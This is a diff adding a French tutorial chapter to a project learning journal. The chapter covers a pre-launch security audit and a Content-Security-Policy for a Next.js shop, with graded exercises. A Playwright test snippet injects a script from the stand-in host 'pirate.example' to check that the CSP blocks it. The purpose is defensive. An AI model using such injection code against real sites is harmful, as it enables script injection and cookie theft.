@@ -20,6 +20,7 @@ Le journal d'apprentissage du projet (cahier, section 9). Chaque étape livrée 
 | [Intermède 4](#intermède-4--un-parcours-dachat-pensé-pour-le-téléphone-d-028) | — | Audit mobile, tri sûr côté API, formulaires GET, boutons porteurs de valeur, IntersectionObserver, frontière client / serveur (D-028) |
 | [Intermède 5](#intermède-5--mesurer-laudience-sans-espionner-d-029) | — | Analyse du trafic sans cookie : empreinte salée du jour, sendBeacon, `after()`, entonnoir de conversion en SQL (`bool_or`, `FILTER`, `array_agg`), index BRIN, simulation reproductible (D-029) |
 | [Intermède 6](#intermède-6--une-recherche-qui-pardonne-d-030) | — | pg_trgm et trigrammes, fonctions IMMUTABLE indexables, recherche en deux niveaux, seuil choisi sur les données, tri par pertinence (D-030) |
+| [Intermède 7](#intermède-7--sécuriser-avant-la-mise-en-ligne-d-031-à-d-034) | — | Audit de sécurité, politique de sécurité du contenu (CSP) et prérendu partiel, défense en profondeur (D-031 à D-034) |
 
 ---
 
@@ -2265,4 +2266,96 @@ C'est ce qui a été fait ensuite :
 - le service renvoie un `NamedTuple` `Resultats(produits, total, approchee)`. Les appels existants qui lisaient `[1]` (le total) continuent de marcher, puisqu'un NamedTuple reste un tuple ; ceux qui déballaient deux valeurs ont été adaptés (`produits, total, _ = …`) ;
 - la route renvoie `PageProduits`, une sous-classe de `Page[ProduitResume]` avec `approchee: bool = False`. L'héritage d'un modèle Pydantic générique garde tous les champs, et les autres listes paginées ne changent pas ;
 - côté boutique, le type `PageProduits = Page<ProduitResume> & { approchee: boolean }` (intersection TypeScript), un compteur « 1 produit proche » et un encadré explicatif (`test_recherche_approchee_est_signalee`).
+</details>
+
+---
+
+# Intermède 7 — Sécuriser avant la mise en ligne (D-031 à D-034)
+
+Avant d'ouvrir un site au public, on fait un **audit** : on vérifie méthodiquement ce qui protège déjà, et on cherche ce qui manque. On ne fait pas une liste générique (« ajouter un pare-feu, du chiffrement… »), on regarde **ce site-ci**. Cet intermède suit les quatre chantiers qui en sont sortis, un par décision.
+
+## 1. L'audit : des faits, pas des impressions
+
+| Question | Comment on l'a vérifié | Résultat |
+|---|---|---|
+| Une bibliothèque a-t-elle une faille connue ? | `npm audit --omit=dev`, `pip-audit -r requirements.txt` | 0 |
+| Le trafic est-il chiffré, les cookies protégés ? | Lecture du `Caddyfile` et de `session.ts` | HTTPS, HSTS, `httpOnly`, `SameSite`, `Secure` |
+| Que peut faire un script injecté ? | Recherche d'un en-tête `Content-Security-Policy` | **Aucune limite** (chantier 1) |
+| Une déconnexion coupe-t-elle vraiment la session ? | Lecture de `auth/routes.py` | **Non**, le jeton reste valable 7 jours (chantier 2) |
+| Peut-on deviner le mot de passe de l'administrateur ? | Lecture du limiteur | Limite par adresse IP **seulement** (chantier 3) |
+| Un mot de passe volé suffit-il ? | — | **Oui** (chantier 4) |
+
+`npm audit` et `pip-audit` comparent les versions installées à des bases publiques de failles (GitHub Advisory, PyPI Advisory). C'est gratuit et rapide : à relancer avant chaque mise à jour.
+
+## 2. Chantier 1 : la politique de sécurité du contenu (D-031)
+
+### Ce que fait une CSP
+
+Une CSP est un en-tête HTTP qui dit au navigateur : « sur cette page, tu ne charges des scripts, des images, des polices… **que** depuis ces endroits ». Tout le reste est refusé, et signalé.
+
+```
+default-src 'self'          # par défaut : seulement notre domaine
+connect-src 'self'          # fetch() seulement vers notre domaine
+base-uri 'self'             # pas de <base href="https://pirate…">
+form-action 'self'          # un formulaire ne peut pas poster ailleurs
+frame-ancestors 'none'      # personne ne peut nous afficher dans un cadre
+object-src 'none'           # pas de plugin (Flash, applets)
+```
+
+C'est une **défense en profondeur** : elle ne sert que si une autre protection a déjà échoué (une injection de script a réussi). Elle limite alors les dégâts. Avec notre politique, un script injecté ne peut pas charger un programme depuis `pirate.example`, ni envoyer `document.cookie` là-bas.
+
+### Le dilemme du nonce et du prérendu
+
+L'idéal serait d'interdire **tout** script en ligne, sauf ceux qui portent un **nonce** : un jeton aléatoire, différent à chaque requête, écrit à la fois dans l'en-tête CSP et dans les balises `<script nonce="…">` légitimes. Un attaquant ne peut pas deviner le nonce de la page qu'il attaque.
+
+Mais un nonce n'existe qu'au moment de la requête. Or le **prérendu partiel** (`cacheComponents`, leçon 0.5) produit l'enveloppe de chaque page **au build**, une fois pour toutes, et Next.js y écrit ses données dans des `<script>` en ligne. Ces scripts n'auraient pas de nonce, et la page cesserait de fonctionner. La documentation de Next.js le dit noir sur blanc : nonce et prérendu partiel sont incompatibles.
+
+C'est une vraie décision d'ingénieur, avec des coûts des deux côtés :
+
+| | Nonce | Sans nonce (choisi) |
+|---|---|---|
+| Script en ligne injecté | bloqué | **exécuté**, mais ne peut rien charger ni envoyer ailleurs |
+| Prérendu, cache, vitesse | perdus : chaque page rendue à chaque visite | conservés |
+| Complexité | forcer le rendu dynamique partout | un en-tête dans `next.config.ts` |
+
+On a choisi la seconde colonne, et **compensé** sa faiblesse en amont : la règle ESLint `react/no-danger` interdit `dangerouslySetInnerHTML`, la seule façon d'écrire du HTML non échappé avec React. Une injection devient alors très improbable, et la CSP n'est qu'un filet de sécurité.
+
+### Tester qu'une protection protège
+
+Une protection non testée n'existe pas. On a vérifié dans les deux sens :
+- **Rien de légitime n'est bloqué** : un script Playwright parcourt la boutique, le panier, la commande et le back-office, en développement **et** avec la build de production (sans `'unsafe-eval'`), et compte les messages « Refused to… » de la console. Résultat : 0.
+- **L'attaque est bloquée** : le même outil injecte un script externe, un `fetch` vers un autre domaine et une balise `<base>`.
+
+```js
+const s = document.createElement('script');
+s.src = 'https://pirate.example/vol.js';
+s.onerror = () => console.log('bloqué');   // c'est ce qui s'affiche
+document.body.append(s);
+```
+
+### Savoir ce qui se passe en production
+
+Avec `report-uri /csp-rapport`, le navigateur envoie un petit JSON à chaque blocage. Le Route Handler l'écrit dans le journal sur **une seule ligne** : `JSON.stringify` neutralise les retours à la ligne, sinon un rapport forgé pourrait fabriquer de fausses lignes de journal (injection de journaux). Le corps est limité à 8 ko et rien n'est stocké.
+
+Piège rencontré en testant : avec `report-to`, Chrome **regroupe** les rapports et les envoie avec du retard. Le navigateur de test se fermait avant l'envoi : le point d'arrivée a été testé séparément, avec `curl`, dans les deux formats.
+
+### Exercices du chantier 1
+
+1. Le fondateur veut ajouter une carte Google Maps sur la page Contact (une `<iframe>`). Quelle directive bloquera la carte, et que faut-il changer ?
+2. Pourquoi `upgrade-insecure-requests` n'est-il envoyé qu'en production ?
+3. Un rapport arrive : `CSP bloquée : "script-src-elem" "chrome-extension://abc…" sur "https://em2d.sn/panier"`. Faut-il corriger la politique ?
+
+<details><summary>Correction de l'exercice 1</summary>
+
+`frame-src 'none'` interdit toute `<iframe>`. Il faut autoriser le domaine précis de la carte, par exemple `frame-src https://www.google.com`, et **rien de plus large**. C'est l'occasion de se demander si un lien « Ouvrir dans Google Maps » ne suffirait pas : un tiers de moins à qui le navigateur du client parle.
+</details>
+
+<details><summary>Correction de l'exercice 2</summary>
+
+Cette directive demande au navigateur de transformer chaque adresse `http://` en `https://`. En développement, les photos viennent de `http://localhost:8000`, qui n'a pas de HTTPS : elles ne s'afficheraient plus. En production, tout passe par Caddy en HTTPS.
+</details>
+
+<details><summary>Correction de l'exercice 3</summary>
+
+Non. C'est une **extension** installée dans le navigateur d'un client qui essaie d'injecter son propre script : la CSP fait son travail. Il faut s'inquiéter quand les blocages se répètent sur une même page avec une adresse de **notre** site ou d'un service que nous avons choisi : là, c'est la politique qui oublie une ressource légitime.
 </details>
